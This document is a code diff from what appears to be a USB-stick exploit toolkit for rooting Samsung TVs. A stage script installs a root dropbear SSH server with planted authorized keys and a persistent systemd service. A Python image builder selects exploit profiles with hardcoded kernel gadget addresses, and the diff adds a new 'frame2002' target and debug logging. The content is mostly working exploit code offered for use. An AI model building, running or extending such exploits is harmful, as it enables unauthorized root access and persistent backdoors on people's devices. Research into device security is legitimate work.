@@ -157,6 +157,7 @@ CHANGED=0
 MARKER=/tmp/.samsung-usb-rooted
 
 log() { echo "$(date '+%F %T') $*" >> $OPT/etc/dropbear/install.log; }
+diag() { echo "$(date '+%F %T') $*" >> "$P2/diag.log" 2>/dev/null; }
 hash_file() { /usr/bin/sha256sum "$1" 2>/dev/null | while read h rest; do echo "$h"; done; }
 copy_changed() {
     src=$1 dst=$2 mode=$3
@@ -167,7 +168,8 @@ copy_changed() {
     fi
 }
 
-[ -r "$P2/dropbearmulti" ] || exit 1
+diag "stage1 start P2=$P2 uid=$(id -u)"
+[ -r "$P2/dropbearmulti" ] || { diag "ABORT: dropbearmulti missing"; exit 1; }
 # Atomic boot guard: several media workers can race through the vulnerable
 # directory before p1 is detached. Exactly one stage proceeds.
 mkdir "$MARKER" 2>/dev/null || exit 0
@@ -179,7 +181,8 @@ mkdir -p $OPT/bin $OPT/etc/dropbear /run/systemd/system || exit 1
 chmod 700 $OPT/etc/dropbear
 log "stage acquired boot guard; p1 detached"
 
-copy_changed "$P2/dropbearmulti" $OPT/bin/dropbearmulti 755 || exit 1
+diag "guard ok, installing"
+copy_changed "$P2/dropbearmulti" $OPT/bin/dropbearmulti 755 || { diag "ABORT: install dropbear"; exit 1; }
 copy_changed "$P2/authorized_keys" $OPT/etc/dropbear/authorized_keys 600 || exit 1
 # Preserve server identity after first install; only seed absent host keys.
 [ -s $OPT/etc/dropbear/dropbear_host_ed25519 ] || /usr/bin/install -m 600 "$P2/dropbear_host_ed25519" $OPT/etc/dropbear/dropbear_host_ed25519
@@ -198,6 +201,7 @@ Restart=always
 RestartSec=2
 UNIT
 /usr/bin/mv -f /run/systemd/system/dropbear-root.service.new /run/systemd/system/dropbear-root.service
+diag "unit written"
 systemctl daemon-reload
 
 if systemctl is-active --quiet dropbear-root.service; then
@@ -229,7 +233,7 @@ def main():
     ap.add_argument("--out", default="out/tv-usb-stick.img")
     ap.add_argument("--trigger", help="pre-built trigger filesystem image (default: plain exFAT)")
     ap.add_argument("--trigger-mb", type=int, default=8, help="p1 size (default: 8 MiB)")
-    ap.add_argument("--exploit-profile", choices=("tv", "lab-dropbear", "q800t", "frame"),
+    ap.add_argument("--exploit-profile", choices=("tv", "lab-dropbear", "q800t", "frame", "frame2002"),
                     help="build the complete cave-copy trigger automatically")
     ap.add_argument("--craft-num-ext", type=int, default=None,
                     help="build p1 with tools/mk_trigger.py instead of using --trigger: "
@@ -281,7 +285,7 @@ def main():
         cave_blob = os.path.join(td, "cave-blob.bin")
         trig_src = os.path.join(td, "p1.img")
         stage_profile = args.exploit_profile
-        cave_profile = {"tv": "tv", "q800t": "nike", "frame": "frame"}.get(stage_profile, "lab")
+        cave_profile = {"tv": "tv", "q800t": "nike", "frame": "frame", "frame2002": "frame2002"}.get(stage_profile, "lab")
         stage_cmd = [sys.executable, os.path.join(here, "build_kernel_stage.py"),
                      "--profile", stage_profile, "--out", stage_bin]
         if args.beacon:
@@ -294,6 +298,7 @@ def main():
             "tv": {"ldm": 0xC053107C, "r5": None},
             "nike": {"ldm": 0xC05455BC, "r5": None},
             "frame": {"ldm": 0xC0733F3C, "r5": 0xC00083D8},
+            "frame2002": {"ldm": 0xC072AA3C, "r5": 0xC00083D8},
             "lab": {"ldm": 0xC04DD17C, "r5": None},
         }[cave_profile]
         trigger_cmd = [sys.executable, os.path.join(here, "mk_trigger.py"), trig_src,
